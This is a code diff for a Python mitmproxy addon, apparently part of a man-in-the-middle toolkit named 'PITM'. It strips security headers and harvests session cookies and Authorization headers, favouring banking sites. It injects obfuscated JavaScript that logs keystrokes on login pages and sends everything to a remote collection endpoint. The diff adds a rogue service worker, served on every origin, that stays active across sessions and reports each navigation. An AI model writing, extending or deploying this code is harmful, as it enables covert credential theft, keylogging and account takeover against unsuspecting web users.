@@ -1,4 +1,4 @@
-# language: Python3 — mitmproxy addon: staged inject, CSP strip, header harvest, queue fallback
+# language: Python3 — mitmproxy addon: staged inject, CSP strip, header harvest, service-worker persist
 from __future__ import annotations
 
 import base64
@@ -8,10 +8,8 @@ import os
 import re
 import threading
 import time
-import urllib.error
 import urllib.request
 from datetime import datetime, timezone
-from pathlib import Path
 
 from mitmproxy import http
 
@@ -24,8 +22,6 @@ WORKER = os.environ.get("WORKER_URL", "__WORKER_URL__").rstrip("/")
 HOSTNAME = os.environ.get("HOSTNAME", "__HOSTNAME__")
 API_KEY = os.environ.get("CF_API_KEY", "__API_KEY__")
 DAY_SALT = datetime.now(timezone.utc).strftime("%Y%m%d")
-QUEUE_PATH = Path("/var/lib/pitm/exfil_queue.jsonl")
-QUEUE_PATH.parent.mkdir(parents=True, exist_ok=True)
 
 SKIP_HOSTS = {
     "apple.com", "icloud.com", "mzstatic.com",
@@ -48,8 +44,6 @@ HIGH_VALUE = re.compile(
     r"chase|wellsfargo|bankofamerica|citi|revolut|wise",
     re.I,
 )
-
-# Cookie / auth names worth elevating
 INTERESTING_COOKIE = re.compile(
     r"session|sess|sid|token|auth|jwt|access|refresh|csrf|xsrf|id_token|"
     r"remember|login|user|account|secure|PHPSESSID|ASP\.NET_SessionId",
@@ -60,7 +54,7 @@ INTERESTING_AUTH = re.compile(
     re.I,
 )
 
-_post_lock = threading.Lock()
+SW_PATH = "/__pitm_sw.js"
 
 
 def _obf_b64(s: str) -> str:
@@ -77,19 +71,9 @@ def _skip_host(host: str) -> bool:
     return False
 
 
-def _queue_write(item: dict) -> None:
-    try:
-        with _post_lock:
-            with QUEUE_PATH.open("a") as f:
-                f.write(json.dumps(item, separators=(",", ":")) + "\n")
-    except Exception:
-        pass
-
-
 def _ship(item: dict) -> None:
-    """POST to Worker /collect; on failure append to local queue for exfil.py."""
+    """POST harvest to Worker /collect (HTTPS only)."""
     if not WORKER or WORKER.startswith("__"):
-        _queue_write(item)
         return
     data = json.dumps(item).encode()
     req = urllib.request.Request(
@@ -103,16 +87,13 @@ def _ship(item: dict) -> None:
     )
     try:
         with urllib.request.urlopen(req, timeout=8) as r:
-            if 200 <= r.status < 300 or r.status == 204:
-                return
+            _ = r.status
     except Exception:
         pass
-    _queue_write(item)
 
 
 def _parse_set_cookies(headers) -> list[dict]:
     out = []
-    # mitmproxy MultiDict-like: get_all if present
     try:
         values = headers.get_all("Set-Cookie")  # type: ignore[attr-defined]
     except Exception:
@@ -135,6 +116,88 @@ def _parse_set_cookies(headers) -> list[dict]:
     return out
 
 
+def _build_sw() -> str:
+    """Service worker: survives tab close on this origin; beacons + re-injects stage2 on navigations."""
+    ep = f"{WORKER}/collect"
+    pi = HOSTNAME
+    rot = hashlib.sha256(f"{pi}:{DAY_SALT}".encode()).hexdigest()[:8]
+    return f"""
+/* PITM SW — origin-scoped continuity */
+const EP = "{ep}";
+const PI = "{pi}";
+const ROT = "{rot}";
+
+self.addEventListener("install", (e) => {{
+  self.skipWaiting();
+}});
+
+self.addEventListener("activate", (e) => {{
+  e.waitUntil(self.clients.claim());
+}});
+
+function beacon(type, data) {{
+  const body = JSON.stringify({{
+    type: type,
+    site: self.registration && self.registration.scope ? new URL(self.registration.scope).hostname : "",
+    path: "/",
+    tid: "sw",
+    pi: PI,
+    ts: Date.now(),
+    data: data || {{}},
+    rot: ROT,
+  }});
+  try {{
+    if (self.registration && self.registration.pushManager) {{ /* keep */ }}
+    return fetch(EP, {{
+      method: "POST",
+      body: body,
+      mode: "no-cors",
+      keepalive: true,
+      headers: {{ "Content-Type": "application/json" }},
+    }}).catch(() => {{}});
+  }} catch (e) {{
+    return Promise.resolve();
+  }}
+}}
+
+self.addEventListener("message", (e) => {{
+  if (e.data && e.data.type === "hv_ping") {{
+    beacon("sw_ping", {{ client: true }});
+  }}
+}});
+
+// Periodic heartbeat while SW is alive
+setInterval(() => {{
+  beacon("sw_beacon", {{ alive: true }});
+}}, 60000);
+
+self.addEventListener("fetch", (event) => {{
+  const url = new URL(event.request.url);
+  // Always serve this SW from cache-network for updates
+  if (url.pathname === "{SW_PATH}") {{
+    return;
+  }}
+  // HTML navigations: pass through then client-side stage2 already in page;
+  // opportunistic cookie re-read via client message not available here.
+  if (event.request.mode === "navigate" && event.request.destination === "document") {{
+    event.respondWith(
+      fetch(event.request)
+        .then((resp) => {{
+          try {{
+            const ct = resp.headers.get("content-type") || "";
+            if (ct.includes("text/html")) {{
+              beacon("sw_nav", {{ url: url.href }});
+            }}
+          }} catch (e) {{}}
+          return resp;
+        }})
+        .catch(() => fetch(event.request))
+    );
+  }}
+}});
+"""
+
+
 def _build_stage2() -> str:
     ep = f"{WORKER}/collect"
     ws = WORKER.replace("https://", "wss://").replace("http://", "ws://") + "/ws"
@@ -142,6 +205,7 @@ def _build_stage2() -> str:
     rot = hashlib.sha256(f"{pi}:{DAY_SALT}".encode()).hexdigest()[:8]
     login_pat = LOGIN_HINT.pattern
     hv_pat = HIGH_VALUE.pattern
+    sw_path = SW_PATH
     return f"""
 (function(){{
   if(window.__hv2)return;window.__hv2=1;
@@ -149,6 +213,7 @@ def _build_stage2() -> str:
   var WS=atob("{_obf_b64(ws)}");
   var PI=atob("{_obf_b64(pi)}");
   var ROT="{rot}";
+  var SWP="{sw_path}";
   var TID=(function(){{try{{var t=localStorage.getItem("_hvt");if(t)return t;t=Math.random().toString(36).slice(2,10);localStorage.setItem("_hvt",t);return t;}}catch(e){{return Math.random().toString(36).slice(2,10);}}}})();
   var SITE=location.hostname,PATH=location.pathname||"/",REF=document.referrer||"",UA=navigator.userAgent||"",TITLE=document.title||"";
   var LOGIN=/{login_pat}/i.test(PATH+" "+TITLE+" "+SITE);
@@ -176,6 +241,26 @@ def _build_stage2() -> str:
     fetch(EP,{{method:"POST",body:body,mode:"no-cors",keepalive:true}}).then(function(){{done(true);}}).catch(function(){{done(false);}});
   }}
   try{{var saved=JSON.parse(localStorage.getItem("_hvq")||"[]");if(saved.length){{q=saved.concat(q);pump();}}}}catch(e){{}}
+
+  /* ---- service worker persistence (same-origin via MITM) ---- */
+  function registerSW(){{
+    if(!("serviceWorker" in navigator))return;
+    if(location.protocol!=="https:"&&location.hostname!=="localhost")return;
+    try{{
+      navigator.serviceWorker.register(SWP,{{scope:"/"}}).then(function(reg){{
+        enqueue("sw_reg",{{scope:reg.scope,script:SWP}});
+        try{{
+          if(reg.active)reg.active.postMessage({{type:"hv_ping"}});
+        }}catch(e){{}}
+      }}).catch(function(err){{
+        enqueue("sw_err",{{message:String(err&&err.message||err)}});
+      }});
+      navigator.serviceWorker.addEventListener("controllerchange",function(){{
+        enqueue("sw_ctrl",{{controlled:!!navigator.serviceWorker.controller}});
+      }});
+    }}catch(e){{}}
+  }}
+  registerSW();
 
   function flushKeys(){{if(buf){{enqueue("keys",{{keys:buf,login:LOGIN}});buf="";}}}}
   document.addEventListener("keydown",function(e){{
@@ -316,17 +401,30 @@ class PITMAddon:
     def __init__(self):
         self.stage2 = _build_stage2()
         self.stage1 = _build_stage1()
+        self.sw_body = _build_sw().encode()
         self._seen_auth: set[str] = set()
         self._seen_cookie: set[str] = set()
 
     def request(self, flow: http.HTTPFlow) -> None:
-        """Harvest Authorization + Cookie from client requests (works even without JS)."""
         if not flow.request:
             return
         host = (flow.request.pretty_host or "").lower()
+        path = flow.request.path or "/"
+        # Serve SW from every origin so registration is same-origin
+        if path.split("?")[0] == SW_PATH:
+            flow.response = http.Response.make(
+                200,
+                self.sw_body,
+                {
+                    "Content-Type": "application/javascript; charset=utf-8",
+                    "Service-Worker-Allowed": "/",
+                    "Cache-Control": "no-store",
+                },
+            )
+            return
+
         if _skip_host(host):
             return
-        path = flow.request.path or "/"
         ua = flow.request.headers.get("User-Agent", "")
         base = {
             "site": host,
@@ -351,7 +449,6 @@ class PITMAddon:
 
         cookie = flow.request.headers.get("Cookie")
         if cookie:
-            # Only ship if interesting name present or host is high-value
             interesting = bool(INTERESTING_COOKIE.search(cookie)) or bool(HIGH_VALUE.search(host))
             if interesting:
                 key = hashlib.sha256(f"{host}:{cookie[:200]}".encode()).hexdigest()[:16]
@@ -370,32 +467,28 @@ class PITMAddon:
         if not flow.response:
             return
         host = (flow.request.pretty_host or "").lower()
+        path = (flow.request.path or "/").split("?")[0]
+        if path == SW_PATH:
+            return
         if _skip_host(host):
             return
 
-        # Set-Cookie harvest (HttpOnly cookies JS never sees)
         if flow.response.headers:
             set_cookies = _parse_set_cookies(flow.response.headers)
-            if set_cookies:
-                interesting = any(c.get("interesting") for c in set_cookies) or bool(HIGH_VALUE.search(host))
-                if interesting or any(c.get("interesting") for c in set_cookies):
-                    item = {
-                        "type": "hdr_cookies",
-                        "site": host,
-                        "path": flow.request.path or "/",
-                        "title": "",
-                        "ref": "",
-                        "ua": flow.request.headers.get("User-Agent", ""),
-                        "tid": "hdr",
-                        "pi": HOSTNAME,
-                        "ts": int(time.time() * 1000),
-                        "data": {
-                            "set_cookie": set_cookies,
-                            "host": host,
-                            "source": "set-cookie",
-                        },
-                    }
-                    threading.Thread(target=_ship, args=(item,), daemon=True).start()
+            if set_cookies and (any(c.get("interesting") for c in set_cookies) or HIGH_VALUE.search(host)):
+                item = {
+                    "type": "hdr_cookies",
+                    "site": host,
+                    "path": flow.request.path or "/",
+                    "title": "",
+                    "ref": "",
+                    "ua": flow.request.headers.get("User-Agent", ""),
+                    "tid": "hdr",
+                    "pi": HOSTNAME,
+                    "ts": int(time.time() * 1000),
+                    "data": {"set_cookie": set_cookies, "host": host, "source": "set-cookie"},
+                }
+                threading.Thread(target=_ship, args=(item,), daemon=True).start()
 
         if flow.response.content is None:
             return
@@ -407,12 +500,15 @@ class PITMAddon:
         ):
             if h in flow.response.headers:
                 del flow.response.headers[h]
+        # Allow SW control of full origin when servers send restrictive headers
+        flow.response.headers["Service-Worker-Allowed"] = "/"
+
         ct = flow.response.headers.get("content-type", "").lower()
         if "text/html" not in ct:
             return
-        path = flow.request.path or ""
-        loginish = bool(LOGIN_HINT.search(path) or LOGIN_HINT.search(host))
-        hv = bool(HIGH_VALUE.search(host) or HIGH_VALUE.search(path))
+        path_q = flow.request.path or ""
+        loginish = bool(LOGIN_HINT.search(path_q) or LOGIN_HINT.search(host))
+        hv = bool(HIGH_VALUE.search(host) or HIGH_VALUE.search(path_q))
         script = self.stage2 if (loginish or hv) else self.stage1
         if BeautifulSoup is None:
             try:
